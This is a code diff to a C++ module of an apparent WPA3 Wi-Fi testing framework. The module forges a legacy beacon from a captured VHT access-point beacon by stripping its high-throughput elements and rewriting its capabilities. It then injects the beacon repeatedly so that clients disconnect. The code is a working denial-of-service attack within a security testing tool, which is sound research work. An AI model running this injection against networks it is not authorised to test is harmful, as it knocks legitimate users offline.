@@ -1,8 +1,10 @@
 #include "attacks/DoS_soft/expected_vht_beacon/expected_vht_beacon.h"
+#include <algorithm>
 #include <chrono>
-#include <tins/tins.h>
-#include "attacks/mc_mitm/wifi_util.h"
+#include "net_parser/dot11/dot11_defs.h"
+#include "net_parser/radiotap_defs.h"
 #include "attacks/components/setup_connections.h"
+#include "attacks/mc_mitm/MonitorSocket.h"
 #include "ex_program/external_actors/ExternalConn.h"
 #include "interrupt.h"
 #include "logger/error_log.h"
@@ -11,11 +13,11 @@
 #include "observer/dmesg_wrapper.h"
 #include "observer/tshark_wrapper.h"
 #include "scan/active/scan_AP.h"
+#include "system/wifi_channel.h"
 #include "visual/result_helper.h"
 namespace wpa3_tester::expected_vht_beacon_attack {
 using namespace std;
 using namespace chrono;
-using namespace Tins;
 // build a legacy-looking beacon from a real VHT beacon
 // keeps only (SSID, rates, DS, TIM, RSN, op-classes)
 // sets capabilities to ESS+ShortPreamble (0x0011)
@@ -23,25 +25,35 @@ using namespace Tins;
 // mac80211 then fires "AP appears to change mode (expected VHT, found legacy)"
 // - disconnects (on 2_4GHz)
 // - on 5GHz disconnect without similar log
-Dot11Beacon build_legacy_beacon(const Dot11Beacon &src) {
-	Dot11Beacon result(src.addr1(), src.addr2());
-	result.addr3(src.addr3());
-	result.interval(src.interval());
-	result.timestamp(src.timestamp());
-	result.capabilities().ess(true);
-	result.capabilities().short_preamble(true);
-	for(const auto &opt: src.options()) {
-		switch(static_cast<Dot11::OptionTypes>(opt.option())) {
-		case Dot11::SSID:
-		case Dot11::SUPPORTED_RATES:
-		case Dot11::DS_SET:
-		case Dot11::TIM:
-		case Dot11::RSN:
-		case Dot11::SUPPORTED_OP_CLASSES: result.add_option(opt); break;
-		default: break; // drops VHT_CAP, VHT_OP, HT_*, ext-rates
+frame_raw_t build_legacy_beacon(const frame_raw_t &src) {
+	const uint16_t rt_len = radiotap::get_rt_len(src);
+	const size_t fixed_start = rt_len + sizeof(dot11::MgmtHdr);
+	if(src.size() < fixed_start + dot11::BEACON_FIXED) return {};
+	// copy radiotap + MgmtHdr + beacon fixed fields verbatim
+	const size_t ie_start = fixed_start + dot11::BEACON_FIXED;
+	frame_raw_t dst(src.begin(), src.begin() + static_cast<ptrdiff_t>(ie_start));
+	// overwrite capabilities (last 2 bytes of beacon fixed): ESS + ShortPreamble = 0x0011
+	const size_t caps_off = fixed_start + sizeof(dot11::Timestamp) + sizeof(dot11::BeaconInterval);
+	dst[caps_off]     = 0x11;
+	dst[caps_off + 1] = 0x00;
+	// copy only allowed IEs
+	static constexpr array<dot11::IE, 6> allowed = {
+		dot11::IE_SSID, dot11::IE_RATES, dot11::IE_DS_PARAM_SET, dot11::IE_TIM,
+		dot11::IE_RSN, dot11::IE_SUPPORTED_OP_CLASSES,
+	};
+	const uint8_t *ies = src.data() + ie_start;
+	const size_t ies_len = src.size() - ie_start;
+	for(size_t i = 0; i + dot11::IE_HDR_SIZE <= ies_len;) {
+		const uint8_t tag = ies[i], len = ies[i + 1];
+		if(i + dot11::IE_HDR_SIZE + len > ies_len) break;
+		if(ranges::find(allowed, static_cast<dot11::IE>(tag)) != allowed.end()) {
+			dst.push_back(tag);
+			dst.push_back(len);
+			dst.insert(dst.end(), ies + i + dot11::IE_HDR_SIZE, ies + i + dot11::IE_HDR_SIZE + len);
 		}
+		i += dot11::IE_HDR_SIZE + len;
 	}
-	return result;
+	return dst;
 }
 static void inject_legacy_beacons(
 	const MacAddr &ap_mac, const string &iface, const int attack_time_sec, const int ms_interval) {
@@ -49,16 +61,12 @@ static void inject_legacy_beacons(
 	const frame_raw_t raw_beacon = scan::RSN_scan(iface, 20, ap_mac); //TODO hardcoded
 	if(raw_beacon.empty()) throw run_err("expected_vht_beacon: AP beacon not found - check channel and AP MAC");
 	log(LogLevel::INFO, "Beacon captured, stripping VHT IEs and injecting");
-	Tins::RadioTap _rt(raw_beacon.data(), raw_beacon.size());
-	const auto *b = _rt.find_pdu<Dot11Beacon>();
-	if(!b) throw run_err("expected_vht_beacon: beacon parse failed");
-	const Dot11Beacon legacy = build_legacy_beacon(*b);
-	RadioTap rt;
-	rt.inner_pdu(legacy);
-	PacketSender sender{ iface };
+	const frame_raw_t legacy = build_legacy_beacon(raw_beacon);
+	if(legacy.empty()) throw run_err("expected_vht_beacon: beacon parse failed");
+	const MonitorSocket sender(iface);
 	const auto end = steady_clock::now() + seconds(attack_time_sec);
 	while(steady_clock::now() < end) {
-		sender.send(rt);
+		sender.send(legacy, Channel{});
 		interruptible_sleep(milliseconds(ms_interval));
 	}
 }
